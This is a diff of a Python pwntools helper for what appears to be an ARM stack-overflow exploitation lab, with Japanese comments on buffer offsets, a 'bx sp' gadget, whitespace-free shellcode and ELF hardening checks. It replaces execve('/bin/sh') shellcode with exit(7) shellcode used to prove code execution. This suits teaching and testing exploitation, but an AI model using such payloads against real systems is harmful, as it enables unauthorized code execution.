@@ -6,7 +6,6 @@ ISA が違うので定数もシェルコードも別物。
 import json
 import re
 import subprocess
-import time
 
 from pwn import asm, context, flat, log, p32
 
@@ -22,42 +21,50 @@ OFF_PC = 260
 GADGET_JUMP_SP = 0x00010488
 # ガジェットが飛ぶ先は「pc を pop した直後の sp」= buf+264。
 OFF_SHELLCODE = OFF_PC + 4
+# スタック上のコードが「本当に走った」ことの証拠にする終了コード。
+# marker 文字列は使わない: ペイロードの中に marker を置くと、題材の
+# `printf("%s\n", buf)` がそのまま出力してしまい、実行していなくても
+# 成功に見える（実際に2回踏んだ）。終了コードなら取り違えようがない。
+EXIT_CODE = 7
 
 
 def shellcode() -> bytes:
-    """execve("/bin/sh", NULL, NULL) の ARM シェルコード（28 バイト）。
+    """`exit(7)` するだけのコード（12 バイト）。走った証拠を終了コードで残す。
 
-    scanf("%s") は空白（0x09-0x0d, 0x20）で入力を切るので、シェルコードのバイト列に
-    その6値を含めてはいけない。素直に書くと `mov r7, #11` の即値が 0x0b になり、
-    `mov r12, #8` のレジスタ番号が 0x0c になって切れる。そこで
-    「3 + 8 = 11」を r7 に作り、余った命令で pc 相対オフセットを 0x0c からずらしている。
-    全バイトが空白を含まないことは tests/test_levels_armhf_wiring.py が見ている。
+    **対話シェルにしない理由**: 題材は `while (scanf("%s", buf) == 1)` なので、
+    main が戻るのは EOF のときだけ。シェルを起こす頃には stdin が閉じていて、
+    `/bin/sh` を execve しても即座に終わる（コマンドを送れない）。だから aarch64 の
+    `gadget_exec_cmd` と同じく「走った証拠を残して exit」にする。
+
+    **文字列を書かない理由**: marker を write() すると、その文字列をペイロードに
+    置くことになり、題材の `printf("%s\n", buf)` が先に出力してしまう。すると
+    「実行していないのに成功」に見える（偽陽性を2回踏んだ）。終了コード 7 なら
+    そんな取り違えは起きない。
+
+    **空白バイト**: `scanf("%s")` は 0x09-0x0d と 0x20 で入力を切る。`mov r0, #7` と
+    `mov r7, #1` はどちらも空白を含まない（`mov r2, #…` は Rd=2 で 0x20 が入るので、
+    長さを扱う write 系はこの題材では書けない）。
     """
     return asm(
         """
-        adr r0, binsh
-        mov r7, #3
-        add r7, r7, #8
-        mov r3, r3
-        mov r3, r3
+        mov r0, #7
+        mov r7, #1
         svc #0
-    binsh:
-        .asciz "/bin/sh"
         """
     )
 
 
-def gadget_address() -> int:
+def gadget_address(name: str = "hello_armhf") -> int:
     """ビルド済みバイナリから `armhf_jump_sp` のアドレスを読む（食い違いの検出用）。"""
     out = subprocess.run(
-        ["arm-linux-gnueabihf-nm", binary("hello_armhf")],
+        ["arm-linux-gnueabihf-nm", binary(name)],
         capture_output=True, text=True, check=True,
     ).stdout
     for line in out.splitlines():
         parts = line.split()
         if len(parts) == 3 and parts[2] == "armhf_jump_sp":
             return int(parts[0], 16)
-    raise RuntimeError("armhf_jump_sp が hello_armhf に無い（make armhf した？）")
+    raise RuntimeError(f"armhf_jump_sp が {name} に無い（make armhf した？）")
 
 
 def elf_facts(name: str) -> dict:
@@ -81,16 +88,11 @@ def elf_facts(name: str) -> dict:
     for line in phdr.splitlines():
         parts = line.split()
         if parts and parts[0] == "GNU_STACK" and len(parts) >= 2:
-            flags = parts[-2]
-            nx = "no" if "E" in flags else "yes"
+            nx = "no" if "E" in parts[-2] else "yes"
             break
     has_relro = "GNU_RELRO" in phdr
-    dyn = run("-dW")
-    bind_now = "BIND_NOW" in dyn
-    if not has_relro:
-        relro = "no"
-    else:
-        relro = "full" if bind_now else "partial"
+    bind_now = "BIND_NOW" in run("-dW")
+    relro = ("full" if bind_now else "partial") if has_relro else "no"
     canary = "yes" if "stack_chk_fail" in run("-sW") else "no"
     return {"relro": relro, "canary": canary, "nx": nx, "pie": pie}
 
@@ -126,29 +128,31 @@ def preflight(name: str, expect: dict) -> bool:
     return ok
 
 
-def shell_after(io, marker: bytes, tries: int = 3) -> bytes:
-    """シェルが起きるのを待って `echo <marker>` を送り、その出力を待つ。
+def make_payload() -> bytes:
+    """Lv1〜Lv3 で使う共通のペイロード（260 バイト + `bx sp` のアドレス + コード）。"""
+    return flat(b"A" * OFF_PC, p32(GADGET_JUMP_SP), shellcode())
 
-    題材は `while (scanf("%s", buf) == 1)` なので、続けて2行送ると2行目は
-    scanf に食われてシェルの入力にならない。EOF で main が戻るまで待つ必要がある。
 
-    待つのは **marker（コマンドの出力）**。pty ではないので送った行は echo されず、
-    `recvuntil(b"echo …")` で待つと必ず外れる。
+def runs_code(name: str) -> bool:
+    """ペイロードを撃って、スタック上のコードが走ったか（終了コード 7 で判定）。
+
+    stdin を閉じて main を戻すのが要点（題材は EOF でしか return しない）。
     """
-    time.sleep(0.35)
-    got = b""
-    for _ in range(tries):
-        try:
-            io.sendline(b"echo " + marker)
-            got += io.recvuntil(marker, timeout=2)
-            break
-        except Exception:                      # noqa: BLE001
-            continue
-    return got
+    io = spawn(name)
+    io.sendline(make_payload())
+    io.shutdown("send")
+    io.recvall(timeout=8)
+    rc = io.poll()
+    io.close()
+    if rc != EXIT_CODE:
+        log.info(f"{name}: rc={rc}（{EXIT_CODE} でない＝コードまで届いていない）")
+        return False
+    return True
 
 
 __all__ = [
-    "OFF_PC", "OFF_SHELLCODE", "GADGET_JUMP_SP", "elf_facts",
-    "shellcode", "gadget_address", "checksec", "preflight", "shell_after",
-    "binary", "process", "spawn", "asm", "flat", "p32", "log", "time",
+    "OFF_PC", "OFF_SHELLCODE", "GADGET_JUMP_SP", "EXIT_CODE",
+    "shellcode", "gadget_address", "elf_facts", "checksec", "preflight",
+    "make_payload", "runs_code",
+    "binary", "process", "spawn", "asm", "flat", "p32", "log",
 ]
